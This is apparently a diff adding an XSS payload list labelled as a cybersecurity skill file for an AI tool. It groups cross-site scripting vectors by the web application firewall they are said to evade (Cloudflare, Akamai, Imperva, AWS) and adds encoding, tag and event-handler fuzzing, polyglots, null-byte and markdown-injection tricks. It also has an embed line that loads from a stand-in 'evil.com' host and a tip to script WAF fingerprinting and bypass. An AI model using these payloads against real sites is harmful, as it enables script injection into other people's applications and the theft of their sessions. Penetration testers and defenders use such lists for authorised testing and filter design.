@@ -1,0 +1,201 @@
+# XSS WAF Bypass Payloads — claude-cybersecurity-skills
+# Use when the WAF blocks standard payloads
+
+# =============================================================================
+# Cloudflare bypasses (known signatures circumvent)
+# =============================================================================
+<svg onload=alert`1`>
+<svg/onload=alert(1)>
+<svG OnLoaD=alert(1)>
+<svg onload=eval(atob('YWxlcnQoMSk='))>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+<script>$=1,alert($)</script>
+<input onfocus=alert(1) autofocus>
+<details/open/ontoggle=alert(1)>
+<audio src/onerror=alert(1)>
+<video src/onerror=alert(1)>
+
+# =============================================================================
+# Akamai bypasses
+# =============================================================================
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<embed src=//evil.com>
+<x x style=behavior:url(#x) >
+<select autofocus onfocus=alert(1)>
+
+# =============================================================================
+# Imperva / Incapsula bypasses
+# =============================================================================
+<svg><svg><script>alert(1)</script></svg></svg>
+<<SCRIPT>alert(1);//<</SCRIPT>
+<iframe src=javascript&colon;alert(1)>
+<meta http-equiv="refresh" content="0; url=javascript:alert(1)">
+
+# =============================================================================
+# AWS WAF bypasses
+# =============================================================================
+<x onload=alert(1)>
+<x onmouseover=alert(1) style="position:fixed;top:0;left:0;width:100%;height:100%">
+<svg><animate attributeName="href" values="javascript:alert(1)" />
+<details ontoggle=alert(1) open>
+<svg><script href=data:,alert(1) />
+
+# =============================================================================
+# Encoding tricks (most WAFs miss these)
+# =============================================================================
+
+# Double URL encode
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+
+# Mixed encoding
+%3cscript%3ealert%28%31%29%3c%2fscript%3e
+
+# HTML entity (decimal)
+&#60;script&#62;alert(1)&#60;/script&#62;
+
+# HTML entity (hex)
+&#x3c;script&#x3e;alert(1)&#x3c;/script&#x3e;
+
+# Unicode escapes (in JavaScript context)
+<script>alert(1)</script>
+
+# Octal escapes (in JavaScript)
+<script>\141lert(1)</script>
+
+# Hex escapes (in JavaScript)
+<script>\x61lert(1)</script>
+
+# =============================================================================
+# Tag fuzzing — try unusual tags
+# =============================================================================
+<acronym onmouseover=alert(1)>x</acronym>
+<bdi onmouseover=alert(1)>x</bdi>
+<dt onmouseover=alert(1)>x</dt>
+<ins onmouseover=alert(1)>x</ins>
+<kbd onmouseover=alert(1)>x</kbd>
+<menu onmouseover=alert(1)>x</menu>
+<pre onmouseover=alert(1)>x</pre>
+<wbr onmouseover=alert(1)>x</wbr>
+
+# Less-common tags that still allow events
+<colgroup onresize=alert(1)>
+<datalist onresize=alert(1)>
+<dialog open onclose=alert(1)>
+<fencedframe onload=alert(1)>
+<frameset onresize=alert(1)></frameset>
+<iframe onbeforeprint=alert(1)>
+<menuitem onresize=alert(1)>
+<output onresize=alert(1)>
+<ruby onresize=alert(1)>
+<samp onresize=alert(1)>
+<source onresize=alert(1)>
+<sub onresize=alert(1)>
+<sup onresize=alert(1)>
+<time onresize=alert(1)>
+<u onresize=alert(1)>
+<wbr onresize=alert(1)>
+
+# =============================================================================
+# Event handler fuzzing
+# =============================================================================
+ontoggle
+onbeforematch
+onerror
+onload
+onpointerenter
+onpointerover
+onpointerleave
+onpointerout
+onpointerdown
+onpointerup
+onpointermove
+onpointercancel
+onpopstate
+onafterprint
+onbeforeprint
+ongotpointercapture
+onlostpointercapture
+ononline
+onoffline
+onresize
+onscroll
+onsearch
+onseeked
+onseeking
+onsubmit
+onunhandledrejection
+onlanguagechange
+onhashchange
+onstorage
+onvisibilitychange
+onfocusin
+onfocusout
+onvolumechange
+onwheel
+oncontextmenu
+oncuechange
+
+# =============================================================================
+# JavaScript scheme variants (URL-context XSS)
+# =============================================================================
+javascript:alert(1)
+javascript%3Aalert%281%29
+javascript&#58;alert(1)
+javascript&#x3a;alert(1)
+java\nscript:alert(1)
+java\tscript:alert(1)
+java%09script:alert(1)
+java\0script:alert(1)
+
+# =============================================================================
+# Polyglot — works in many contexts when WAF can't pattern-match
+# =============================================================================
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+
+# Original by 0xsobky:
+javascript:/*-->]]>%0d%0a</script></title></textarea></noscript></style></listing></xmp></pre><svg onload=alert(1)//>
+
+# =============================================================================
+# Comment-bypass tricks
+# =============================================================================
+<scrip<!--asd-->t>alert(1)</scri<!--asd-->pt>
+<scrip<script>t>alert(1)</scrip</script>t>
+
+# =============================================================================
+# Newline-bypass
+# =============================================================================
+<scrip
+t>alert(1)</scrip
+t>
+
+# =============================================================================
+# Null-byte bypass
+# =============================================================================
+<scrip%00t>alert(1)</scrip%00t>
+
+# =============================================================================
+# Markdown injection (for markdown-rendering apps)
+# =============================================================================
+[link](javascript:alert(1))
+[link](javascript&colon;alert(1))
+[link](j&#97;vascript:alert(1))
+![alt](javascript:alert(1))
+<a href="j%0Aavascript:alert(1)">click</a>
+
+# =============================================================================
+# Filter break on attribute parser confusion
+# =============================================================================
+<img/src="x"/onerror=alert(1)>
+<svg<svg>><script>alert(1)//
+<svg><foreignObject><html xmlns="http://www.w3.org/1999/xhtml"><script>alert(1)</script></html></foreignObject></svg>
+
+# =============================================================================
+# Final fallback — break out of all common contexts
+# =============================================================================
+'"></style></script></textarea></title></noscript></template><img src=x onerror=alert(1)>
+
+# =============================================================================
+# Pro tip: try one variation at a time
+# WAFs often block one bypass pattern but miss adjacent ones
+# Build a script that fuzzes through each → fingerprint the WAF → target the bypass
+# =============================================================================
